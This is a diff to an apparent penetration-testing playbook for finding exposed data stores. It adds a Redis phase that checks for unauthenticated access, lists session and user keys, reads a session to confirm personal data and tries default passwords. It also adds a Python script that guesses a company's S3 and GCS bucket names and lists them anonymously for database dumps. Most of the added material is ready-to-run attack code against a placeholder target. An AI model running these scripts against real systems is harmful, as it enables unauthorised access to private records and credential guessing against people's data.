@@ -224,7 +224,46 @@ curl -s "${TARGET}:5050/" --max-time 5 | grep -i "pgadmin"
 curl -s "${TARGET}:5050/pgadmin4/" --max-time 5 | grep -i "pgadmin"
 ```
 
-## Phase 8: S3/GCS/Azure buckets with database exports
+## Phase 8: redis-cli direct testing
+
+```bash
+TARGET_HOST="target.example.com"
+
+# redis-cli is now available (redis-tools package)
+# Test for unauthenticated Redis access
+redis-cli -h "$TARGET_HOST" -p 6379 ping 2>/dev/null
+# PONG = connected without password
+
+if redis-cli -h "$TARGET_HOST" -p 6379 ping 2>/dev/null | grep -q "PONG"; then
+    echo "REDIS UNAUTHENTICATED ACCESS CONFIRMED"
+    
+    # Count total keys
+    redis-cli -h "$TARGET_HOST" -p 6379 DBSIZE
+    
+    # List session key patterns (do not dump all)
+    redis-cli -h "$TARGET_HOST" -p 6379 KEYS "sess:*" 2>/dev/null | head -5
+    redis-cli -h "$TARGET_HOST" -p 6379 KEYS "session:*" 2>/dev/null | head -5
+    redis-cli -h "$TARGET_HOST" -p 6379 KEYS "user:*" 2>/dev/null | head -5
+    redis-cli -h "$TARGET_HOST" -p 6379 KEYS "cache:user*" 2>/dev/null | head -5
+    
+    # Fetch ONE session to verify PII content
+    FIRST_KEY=$(redis-cli -h "$TARGET_HOST" -p 6379 KEYS "sess:*" 2>/dev/null | head -1)
+    if [ -n "$FIRST_KEY" ]; then
+        redis-cli -h "$TARGET_HOST" -p 6379 GET "$FIRST_KEY" | head -5
+    fi
+fi
+
+# If password required, try common defaults
+for pwd in "" "redis" "password" "123456" "admin" "root"; do
+    result=$(redis-cli -h "$TARGET_HOST" -p 6379 -a "$pwd" ping 2>/dev/null)
+    if echo "$result" | grep -q "PONG"; then
+        echo "Redis accessible with password: '${pwd}'"
+        break
+    fi
+done
+```
+
+## Phase 9: S3/GCS/Azure buckets with database exports
 
 ```bash
 TARGET_NAME="target-company"  # adjust to actual company/product name
@@ -261,15 +300,74 @@ for bucket in "${BUCKET_NAMES[@]}"; do
 done
 ```
 
+## Phase 10: boto3 / google-cloud-storage Python S3/GCS access
+
+```python
+#!/usr/bin/env python3
+# Test S3 bucket for unauthenticated read access
+import boto3
+from botocore import UNSIGNED
+from botocore.client import Config
+
+TARGET_NAME = "target-company"  # adjust to actual target name
+
+BUCKET_NAMES = [
+    f"{TARGET_NAME}-backup", f"{TARGET_NAME}-backups",
+    f"{TARGET_NAME}-db", f"{TARGET_NAME}-database",
+    f"{TARGET_NAME}-export", f"{TARGET_NAME}-data",
+    f"{TARGET_NAME}-dumps", f"{TARGET_NAME}-prod",
+    f"{TARGET_NAME}-users", f"{TARGET_NAME}-customers",
+]
+
+s3 = boto3.client("s3", config=Config(signature_version=UNSIGNED), region_name="us-east-1")
+
+for bucket in BUCKET_NAMES:
+    try:
+        resp = s3.list_objects_v2(Bucket=bucket, MaxKeys=10)
+        objects = resp.get("Contents", [])
+        if objects:
+            print(f"OPEN S3 BUCKET: s3://{bucket}/")
+            for obj in objects:
+                key = obj["Key"]
+                size = obj["Size"]
+                # Look for database exports
+                if any(ext in key.lower() for ext in [".sql", ".csv", ".json", ".bak", "backup", "dump", "export"]):
+                    print(f"  POTENTIAL DB EXPORT: {key} ({size} bytes)")
+    except Exception as e:
+        if "NoSuchBucket" not in str(e) and "AccessDenied" not in str(e):
+            print(f"  {bucket}: {e}")
+
+# GCS bucket testing
+from google.cloud import storage as gcs
+from google.auth.credentials import AnonymousCredentials
+
+client = gcs.Client(project="test", credentials=AnonymousCredentials())
+for bucket_name in BUCKET_NAMES:
+    try:
+        bucket = client.get_bucket(bucket_name)
+        blobs = list(client.list_blobs(bucket_name, max_results=10))
+        if blobs:
+            print(f"OPEN GCS BUCKET: gs://{bucket_name}/")
+            for blob in blobs:
+                if any(ext in blob.name.lower() for ext in [".sql", ".csv", "backup", "dump", "users"]):
+                    print(f"  DB EXPORT: {blob.name}")
+    except Exception as e:
+        if "404" not in str(e) and "403" not in str(e):
+            pass
+```
+
 ## Tools
 
 | Tool | Use | Notes |
 |------|-----|-------|
 | curl | HTTP probe for all services | Always available |
 | nmap | Port scan for exposed database ports | Available in image |
-| nc (netcat) | Redis direct protocol testing | Available in image |
+| redis-cli | Direct Redis testing (unauthenticated access, key enumeration) | Available after rebuild |
+| nc (netcat) | Redis raw protocol fallback | Available in image |
 | nuclei | Exposed panel detection templates | `nuclei -t exposed-panels/ -t misconfiguration/` |
 | jq | Elasticsearch/Kibana response parsing | Always available |
+| boto3 | Unauthenticated S3 bucket access verification | Available after rebuild |
+| google-cloud-storage | GCS bucket access verification | Available after rebuild |
 
 ## Completion self-check
 
